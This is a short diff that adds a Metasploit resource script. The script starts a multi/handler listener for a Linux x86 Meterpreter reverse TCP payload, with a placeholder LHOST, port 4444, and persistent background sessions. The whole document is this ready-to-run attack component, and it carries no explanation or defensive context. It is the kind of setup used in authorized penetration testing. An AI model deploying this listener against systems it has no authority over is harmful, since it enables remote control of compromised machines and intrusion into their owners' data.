@@ -1,0 +1,6 @@
+use exploit/multi/handler
+set payload linux/x86/meterpreter/reverse_tcp
+set LHOST YOUR_IP
+set LPORT 4444
+set ExitOnSession false
+run -j
